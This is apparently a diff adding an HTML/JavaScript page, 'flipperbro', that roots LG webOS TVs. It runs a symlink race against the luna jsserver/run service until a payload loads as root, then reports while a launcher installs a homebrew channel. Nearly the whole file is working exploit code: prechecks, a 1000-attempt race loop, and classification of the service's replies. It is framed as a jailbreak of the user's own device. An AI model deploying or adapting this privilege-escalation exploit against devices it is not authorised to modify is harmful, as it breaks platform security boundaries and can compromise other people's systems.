@@ -1,0 +1,390 @@
+<!DOCTYPE html>
+<html>
+
+<head>
+	<meta charset="UTF-8">
+	<title>flipperbro</title>
+	<style>
+		html {
+			height: 100%
+		}
+
+		body {
+			background: #000;
+			color: #fff;
+			font: 24px/1.5 system-ui;
+			margin: 0;
+			padding: 2rem;
+			box-sizing: border-box;
+			height: 100%;
+			display: flex;
+			flex-direction: column;
+		}
+
+		#tvinfo {
+			white-space: pre-wrap;
+			color: #7ff;
+			margin-bottom: 1rem;
+		}
+
+		#status {
+			font-size: 2rem;
+			font-weight: bold;
+			min-height: 3rem;
+			margin-bottom: 1rem;
+		}
+
+		#log {
+			flex: 1 1 auto;
+			min-height: 0;
+			overflow-y: auto;
+		}
+
+		#log .time {
+			color: gray;
+		}
+
+		.red {
+			color: #ff7474;
+		}
+
+		.green {
+			color: #7dff9b;
+		}
+
+		.blue {
+			color: #69ddff;
+		}
+	</style>
+</head>
+
+<body>
+	<h1>flipperbro</h1>
+	<div id="tvinfo"></div>
+	<div id="status"></div>
+	<div id="log"></div>
+
+	<script>
+		(function () {
+			'use strict';
+
+			// This page drives the race that roots the TV. The launcher opens it in a WAM
+			// app (WAM = Web App Manager) with one query parameter:
+			//
+			//   base - the race directory on the TV, for example /tmp/flipperbro-race-123
+			//
+			// A native flipper process on the TV flips a symlink between
+			// the trusted directory and our payload as fast as it can. We keep calling
+			// luna://com.webos.service.jsserver/run asking it to load the service behind
+			// that symlink. When jsserver takes the bait at the right moment, it loads
+			// our payload and runs it as root. The payload pings the launcher, which
+			// tells us via /status that we can stop - and afterwards it sends us one
+			// message per phase of the rest of the rooting, for the big status line.
+
+			const tvinfoDiv = document.getElementById('tvinfo');
+			const statusDiv = document.getElementById('status');
+			const logDiv = document.getElementById('log');
+
+			const base = new URLSearchParams(location.search).get('base');
+
+			// constants of the exploit - stage.sh on the TV knows them too
+			const trusted = '/usr/palm/services/com.palm.service.devmode';  // the trusted service directory jsserver is allowed to load
+			const attempts = 1000;  // race paths the flipper preallocates in stage.sh, keep the two constants in sync
+
+			// race state
+			let attemptIndex = 0;    // attempts done so far (also the N in linkN)
+			let raceFinished = false;  // once true, every later step does nothing
+			const resultCounts = { ok: 0, chdir: 0, launch: 0, setappid: 0, enoent: 0, module: 0, other: 0, timeout: 0 };
+			let errorExamples = {};  // first raw response of each non-ok category, for the curious
+
+			// the big line on top of the screen tells the user what phase we are in
+			function setStatus(text, color) {
+				statusDiv.textContent = text;
+				statusDiv.className = color || '';
+			}
+
+			setStatus('getting ready...', 'blue');
+
+			// queue logs (promise chain trick), so they arrive back in the correct order
+			let logQueue = Promise.resolve();
+
+			function log(message, color) {
+				// append to the on-screen log with a gray HH:MM:SS.mmm timestamp
+				const text = typeof message === 'string' ? message : JSON.stringify(message);
+				const entry = document.createElement('div');
+				if (color)
+					entry.className = color;
+				const time = document.createElement('span');
+				time.className = 'time';
+				time.textContent = new Date().toLocaleTimeString([], {
+					hourCycle: 'h23',
+					hour: '2-digit',
+					minute: '2-digit',
+					second: '2-digit',
+					fractionalSecondDigits: 3
+				});
+				entry.appendChild(time);
+				entry.appendChild(document.createTextNode(' ' + text));
+				logDiv.appendChild(entry);
+				logDiv.scrollTop = logDiv.scrollHeight;
+
+				// and send it to the launcher's console too, after whatever came before it.
+				// logging should never break the race, so ignore network errors
+				logQueue = logQueue
+					.then(() => fetch('/log?m=' + encodeURIComponent(text)))
+					.catch(() => { });
+			}
+
+			const sleep = ms => new Promise(resolve => setTimeout(resolve, ms));
+
+			// whichever luna bridge this WAM app exposes
+			function newBridge() {
+				if (typeof webOSServiceBridge === 'function')
+					return new webOSServiceBridge();
+				if (typeof PalmServiceBridge === 'function')
+					return new PalmServiceBridge();
+				return null;
+			}
+
+			// call a luna service, resolve with its raw response text.
+			// unlike manifestbro's call(), we don't parse the reply for the caller:
+			// the race sorts jsserver replies by grepping the raw text, and some of
+			// those replies aren't valid json anyway. the one caller that wants an
+			// object (tv info) parses it at the call site
+			function call(uri, data, timeoutMs) {
+				return new Promise((resolve, reject) => {
+					const bridge = newBridge();
+					if (!bridge)
+						return reject(new Error('this app has no service bridge'));
+					let done = false;
+					setTimeout(() => {
+						if (!done) {
+							done = true;
+							reject(new Error(uri + ' timeout'));
+						}
+					}, timeoutMs || 12000);
+					bridge.onservicecallback = message => {
+						if (done)
+							return;
+						done = true;
+						resolve(String(message));
+					};
+					bridge.call(uri, JSON.stringify(data || {}));
+				});
+			}
+
+			// sort a jsserver response into a bucket, so we can count how far each attempt
+			// got; 'ok' means it really ran something (the trusted service or our payload)
+			function classifyResponse(responseText) {
+				let response = null;
+				try {
+					response = JSON.parse(responseText);
+				} catch (e) { }
+				if (response && response.returnValue === true)
+					return 'ok';
+				if (responseText.indexOf('Rejected to chdir') !== -1)
+					return 'chdir';
+				if (responseText.indexOf('Rejected service launch') !== -1)
+					return 'launch';
+				if (responseText.indexOf('SetAppid') !== -1 || responseText.indexOf('SetAppId') !== -1)
+					return 'setappid';
+				if (responseText.indexOf('Cannot find module') !== -1)
+					return 'module';
+				if (responseText.indexOf('ENOENT') !== -1)
+					return 'enoent';
+				return 'other';
+			}
+
+			// one jsserver/run call: jsserver writes the control file (controlN), which makes
+			// the flipper advance to the next symlink, and then chdirs into the target
+			// path (linkN) - the symlink we want it to flip
+			async function callRunService(targetPath, controlPath) {
+				if (!newBridge()) {
+					finishRace('no-bridge');
+					throw new Error('this app has no service bridge');
+				}
+				let responseText;
+				try {
+					responseText = await call('luna://com.webos.service.jsserver/run',
+						{ inputParams: 't -- ' + controlPath + ' zzz ' + targetPath + ' x' }, 10000);
+				} catch (e) {
+					return { category: 'timeout', responseText: String(e) };
+				}
+				const category = classifyResponse(responseText);
+				if (category !== 'ok' && !errorExamples[category])
+					errorExamples[category] = responseText.slice(0, 1200);
+				return { category, responseText };
+			}
+
+			// "ok=3 chdir=1 launch=0 ..." - convert the counters into one readable line
+			function summarizeCounts() {
+				return Object.keys(resultCounts).map(name => name + '=' + resultCounts[name]).join(' ');
+			}
+
+			// tell the launcher why we are done (when the race is lost, it waits for this)
+			function postFinalReport(finishReason) {
+				try {
+					const request = new XMLHttpRequest();
+					request.open('POST', 'report', true);
+					request.setRequestHeader('Content-Type', 'application/json');
+					request.send(JSON.stringify({
+						finishReason: finishReason,
+						attemptsCompleted: attemptIndex,
+						resultCounts: resultCounts,
+						isFinal: true
+					}));
+				} catch (e) { }
+			}
+
+			// end the race exactly once (the guard makes repeated calls safe), and tell
+			// the user in plain words what the outcome means
+			function finishRace(finishReason) {
+				if (raceFinished)
+					return;
+				raceFinished = true;
+				postFinalReport(finishReason);
+				document.title = finishReason + ' ' + summarizeCounts();
+
+				if (finishReason === 'won') {
+					// the launcher saw the payload's /won ping and told us to stop - we only
+					// check for that on every 5th attempt, so the win was at attempt N or earlier
+					setStatus('ROOTED!', 'green');
+					log('We are ROOT! (we won the race by attempt ' + attemptIndex + ')', 'green');
+					watchLauncherMessages();
+				} else if (finishReason === 'exhausted') {
+					setStatus('the race was lost', 'red');
+					log('no luck in ' + attempts + ' attempts - try runnin the script on your computer again', 'red');
+				} else if (finishReason.indexOf('precheck-link') === 0) {
+					// if you work at LG and are reading this, please, please make webOS a more open platform :(
+					// just look at all the cool stuff people are creating with root access;
+					// many of those things don't really need a rooted TV on other platforms.
+					setStatus('this TV is patched against the race :(', 'red');
+					log('the TV refuses a symlink to the trusted service', 'red');
+				} else {
+					setStatus('the race cannot run on this TV', 'red');
+					log(finishReason, 'red');
+				}
+			}
+
+			// ask the launcher whether the race is already over (it saw the root ping)
+			async function shouldStop() {
+				try {
+					const response = await fetch('status?x=' + Date.now());
+					return (await response.json()).stop === true;
+				} catch (e) {
+					return false;
+				}
+			}
+
+			// after the win the launcher drives on: it installs the homebrew channel and
+			// sends us a message for every phase (not us as this html race page, but the python3 script which we will poll every 2s and whcich holds the status),
+			// until it is done and goes away - the last message then stays on screen
+			async function watchLauncherMessages() {
+				let last = null;
+				while (true) {
+					let data;
+					try {
+						const response = await fetch('status?x=' + Date.now());
+						data = await response.json();
+					} catch (e) {
+						return;
+					}
+					if (data.message && data.message !== last) {
+						last = data.message;
+						setStatus(data.message, 'green');
+						log(data.message, 'green');
+					}
+					await sleep(2000);
+				}
+			}
+
+			// two sanity checks before the real attempts, so we don't waste the batch:
+			// the trusted path itself must load, and so must a symlink pointing to it
+			async function runPrechecks() {
+				setStatus('checking this TV...', 'blue');
+
+				log('check 1/2: jsserver must load the trusted service');
+				const direct = await callRunService(trusted, base + '/precheck-direct');
+				if (direct.category !== 'ok') {
+					resultCounts[direct.category]++;
+					log('check 1/2 failed: ' + direct.responseText, 'red');
+					return finishRace('precheck-direct-' + direct.category);
+				}
+
+				log('check 2/2: jsserver must load a symlink to it');
+				const link = await callRunService(base + '/precheck-link', base + '/precheck-control');
+				if (link.category !== 'ok') {
+					resultCounts[link.category]++;
+					log('check 2/2 failed: ' + link.responseText, 'red');
+					return finishRace('precheck-link-' + link.category);
+				}
+
+				log('checks passed');
+			}
+
+			// the actual race: every attempt asks jsserver to load a fresh symlink path
+			async function runAttempts() {
+				while (!raceFinished) {
+					if (attemptIndex >= attempts)
+						return finishRace('exhausted');
+					const result = await callRunService(base + '/link' + attemptIndex, base + '/control' + attemptIndex);
+					resultCounts[result.category]++;
+					attemptIndex++;
+					setStatus('racing for root... ' + attemptIndex + '/' + attempts, 'blue');
+					if (attemptIndex % 50 === 0)
+						log(attemptIndex + '/' + attempts + ' ' + summarizeCounts(), 'blue');
+					if (attemptIndex % 5 === 0 && await shouldStop())
+						finishRace('won');
+				}
+			}
+
+			async function run() {
+				// show on screen which TV we are rooting (will help us a lot if the person just send us a photo of the TV with comment "not working")
+				try {
+					log('getting TV info');
+					// unlike manifestbro's call(), ours answers with the luna reply as a
+					// JSON string, so parse it - on failure show '?'s like manifestbro does
+					const tvInfo = JSON.parse(await call('luna://com.webos.service.tv.systemproperty/getSystemInfo',
+						{ keys: ['modelName', 'otaId', 'firmwareVersion', 'sdkVersion'] }).catch(() => '{}'));
+					let tvInfoHuman = `${tvInfo.modelName ?? '?'} (otaId ${tvInfo.otaId ?? '?'}, ` +
+						`firmware ${tvInfo.firmwareVersion ?? '?'}, sdkVersion ${tvInfo.sdkVersion ?? '?'})`;
+					tvinfoDiv.textContent = tvInfoHuman;
+					log(tvInfoHuman);  // the log also goes to the computer
+				} catch (e) {
+					log('could not read the TV info: ' + e);
+				}
+
+				log('race setup: ' + attempts + ' attempts in ' + base + ' against ' + trusted);
+
+				// the launcher stages the race files on the TV while this page is already
+				// on screen - wait for its go-ahead, the race paths only exist after that
+				// (its staging ssh gives up after 5 minutes - keep the label in sync with
+				// give_up_after in manifestbro.py)
+				setStatus('the computer is preparing the race files... (timeout 5 minutes)', 'blue');
+				while (true) {
+					let status;
+					try {
+						status = await (await fetch('status?x=' + Date.now(), { cache: 'no-store' })).json();
+					} catch (e) {
+						// the launcher went away (staging failed?) - there is nothing left to wait for
+						setStatus('the computer went away - see its output', 'red');
+						log('the launcher stopped answering before the race could start', 'red');
+						raceFinished = true;
+						return;
+					}
+					if (status.staged === true)
+						break;
+					await sleep(500);
+				}
+
+				await runPrechecks();
+				if (!raceFinished)
+					await runAttempts();
+			}
+
+			run().catch(e => finishRace('error: ' + e));
+		}());
+	</script>
+</body>
+
+</html>
